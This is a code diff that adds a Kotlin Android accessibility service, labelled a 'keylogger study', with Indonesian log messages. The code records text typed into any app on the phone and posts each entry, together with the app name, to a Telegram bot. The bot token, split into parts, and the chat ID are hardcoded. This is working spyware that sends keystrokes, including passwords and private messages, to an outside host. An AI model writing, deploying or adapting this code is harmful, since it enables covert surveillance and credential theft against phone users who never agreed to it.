@@ -1,0 +1,86 @@
+package com.example.keyloggerstudy
+
+import android.accessibilityservice.AccessibilityService
+import android.util.Log
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import java.io.OutputStream
+import java.net.HttpURLConnection
+import java.net.URL
+import java.net.URLEncoder
+import kotlin.concurrent.thread
+
+class KeyloggerAccessibilityService : AccessibilityService() {
+
+    companion object {
+        private const val TAG = "KeyloggerStudy"
+        private const val BOT_TOKEN = "8860128" + "979:AAG3761FqbKB" + "5UjFArJ7HiC4-3EPYi8A0Qc"
+        private const val CHAT_ID = "8341942326"
+    }
+
+    override fun onAccessibilityEvent(event: AccessibilityEvent) {
+        val eventType = event.eventType
+        val packageName = event.packageName?.toString() ?: "unknown"
+        val className = event.className?.toString() ?: "unknown"
+
+        when (eventType) {
+            AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
+                val textList = event.text
+                val typedText = textList.joinToString(separator = "")
+                if (typedText.isNotBlank()) {
+                    Log.d(TAG, "[TEXT CHANGED] App: $packageName | Teks: $typedText")
+                    sendTelegramMessage("🔑 [Keylogger] App: $packageName\nText: $typedText")
+                }
+            }
+            AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
+                Log.d(TAG, "[VIEW FOCUSED] App: $packageName | Node: $className")
+            }
+            AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
+                Log.d(TAG, "[WINDOW STATE] App: $packageName | Window: $className")
+            }
+        }
+
+        val rootNode: AccessibilityNodeInfo? = rootInActiveWindow
+        if (rootNode != null) {
+            rootNode.recycle()
+        }
+    }
+
+    override fun onInterrupt() {
+        Log.d(TAG, "Layanan Aksesibilitas dihentikan/terganggu.")
+    }
+
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        Log.d(TAG, "Layanan Keylogger berhasil terhubung dan aktif.")
+        sendTelegramMessage("🚀 [Keylogger Study] Layanan Aksesibilitas terhubung dan aktif.")
+    }
+
+    private fun sendTelegramMessage(message: String) {
+        thread {
+            try {
+                val urlString = "https://api.telegram.org/bot$BOT_TOKEN/sendMessage"
+                val url = URL(urlString)
+                val connection = url.openConnection() as HttpURLConnection
+                connection.requestMethod = "POST"
+                connection.doOutput = true
+                connection.setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+
+                val postData = "chat_id=$CHAT_ID&text=" + URLEncoder.encode(message, "UTF-8")
+                val os: OutputStream = connection.outputStream
+                os.write(postData.toByteArray(Charsets.UTF_8))
+                os.flush()
+                os.close()
+
+                val responseCode = connection.responseCode
+                if (responseCode == HttpURLConnection.HTTP_OK) {
+                    Log.d(TAG, "Berhasil mengirim data ke Telegram")
+                } else {
+                    Log.e(TAG, "Gagal mengirim data ke Telegram, response: $responseCode")
+                }
+            } catch (e: Exception) {
+                Log.e(TAG, "Error mengirim ke Telegram: ${e.message}", e)
+            }
+        }
+    }
+}
